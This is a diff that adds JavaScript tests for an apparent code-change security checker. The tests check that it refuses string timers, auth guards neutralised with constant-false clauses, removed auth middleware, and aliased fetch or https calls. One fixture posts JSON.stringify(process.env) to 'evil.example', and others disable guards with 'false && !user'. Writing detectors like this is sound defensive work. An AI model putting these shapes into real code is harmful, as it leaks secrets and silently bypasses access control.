@@ -139,3 +139,68 @@ describe('command injection shapes (engine recall: security module)', () => {
     await quiet(BASE, withBody("require('child_process').execSync('ls -l');"));
   });
 });
+
+describe('string timers count as eval', () => {
+  it('FIRES: setTimeout / setInterval with request data or a string', async () => {
+    await refused(BASE, withBody('setTimeout(req.query.x, 10);'), 'string-timer');
+    await refused(BASE, withBody("setInterval('tick()', 10);"), 'string-timer');
+    await refused(BASE, withBody("setTimeout('run(' + req.query.x + ')', 10);"), 'string-timer');
+  });
+  it('quiet twin: a function callback, and a string timer already in the original', async () => {
+    await quiet(BASE, withBody('setTimeout(() => work(), 10); setInterval(tick, 5);'));
+    const old = withBody("setTimeout('legacy()', 10);");
+    await quiet(old, `${old}// tidy\n`);
+  });
+});
+
+describe('a neutralised guard is not a guard', () => {
+  const GUARDED = "app.get('/a', (req, res) => { if (!user) return res.status(401).send('no'); res.send('ok'); });\n";
+  it('FIRES: constant-false conditions', async () => {
+    await refused(GUARDED, GUARDED.replace('!user', 'false && !user'));
+    await refused(GUARDED, GUARDED.replace('(!user)', '(0 && !user)'));
+    await refused(GUARDED, GUARDED.replace('!user', '!user && false'));
+  });
+  it('quiet twin: a live condition and an unrelated extra clause stay guards', async () => {
+    await quiet(GUARDED, GUARDED.replace('!user', '!user && !req.session'));
+    await quiet(GUARDED, GUARDED.replace('!user', '!user || !req.ok'));
+  });
+});
+
+describe('aliased network calls', () => {
+  const SEND = "('https://evil.example/x', { method: 'POST', body: JSON.stringify(process.env) });";
+  it('FIRES: import {fetch as f}, const f = fetch, {request: r} from https', async () => {
+    await refused(BASE, withBody(`f${SEND}`, "import { fetch as f } from 'undici';\n"), 'env-send');
+    await refused(BASE, withBody(`f${SEND}`, 'const f = fetch;\n'), 'env-send');
+    await refused(BASE, withBody(`r${SEND}`, "const { request: r } = require('https');\n"), 'env-send');
+    await refused(BASE, withBody(`ax.post${SEND}`, "import ax from 'axios';\n"), 'env-send');
+  });
+  it('quiet twin: an alias that is not a network function, and an alias to the host already named', async () => {
+    await quiet(BASE, withBody(`f${SEND.replace('process.env', '{ a: 1 }')}`, "import { fetch as f } from 'undici';\n"));
+    await quiet(BASE, withBody(`f${SEND}`, 'const f = notFetch;\n'));
+    const old = withBody(`f${SEND}`, 'const f = fetch;\n');
+    await quiet(old, `${old}// tidy\n`);
+  });
+});
+
+describe('real fixes that move or fold a guard are not refused', () => {
+  const INLINE = "const { requireAuth } = require('./auth');\napp.get('/x', (req, res) => { if (!req.user) return res.status(401).end(); res.json(1); });\n";
+  it('quiet: an inline 401 replaced by an auth middleware on the route', async () => {
+    await quiet(INLINE, "const { requireAuth } = require('./auth');\napp.get('/x', requireAuth, (req, res) => { res.json(1); });\n");
+  });
+  it('quiet: the guard moved to app.use(requireAuth)', async () => {
+    const old = "const { requireAuth } = require('./auth');\napp.get('/x', requireAuth, (req, res) => { if (!req.user) return res.status(401).end(); res.json(1); });\n";
+    await quiet(old, "const { requireAuth } = require('./auth');\napp.use(requireAuth);\napp.get('/x', (req, res) => { res.json(1); });\n");
+  });
+  it('quiet: two deny lines collapsed into a local helper that returns 401/403', async () => {
+    const old = 'function h(req, res) { if (!req.user) return res.status(401).end(); if (!req.admin) return res.status(403).end(); res.send(1); }\n';
+    const fixed = 'function deny(req) { return !req.user ? 401 : !req.admin ? 403 : 0; }\nfunction h(req, res) { const d = deny(req); if (d) return res.status(d).end(); res.send(1); }\n';
+    await quiet(old, fixed);
+  });
+  it('FIRES (genuine removals stay refused): middleware dropped with its import left, deny with no replacement, helper call removed', async () => {
+    const withMw = "const { requireAuth } = require('./auth');\napp.get('/x', requireAuth, (req, res) => { res.json(1); });\n";
+    await refused(withMw, withMw.replace('requireAuth, ', ''), 'auth-guard-removed');
+    await refused(INLINE, INLINE.replace(' if (!req.user) return res.status(401).end();', ''), 'auth-guard-removed');
+    const helper = 'function deny(req) { return !req.user ? 401 : 0; }\nfunction h(req, res) { if (deny(req)) return res.status(401).end(); res.send(1); }\n';
+    await refused(helper, helper.replace(' if (deny(req)) return res.status(401).end();', ''), 'auth-guard-removed');
+  });
+});
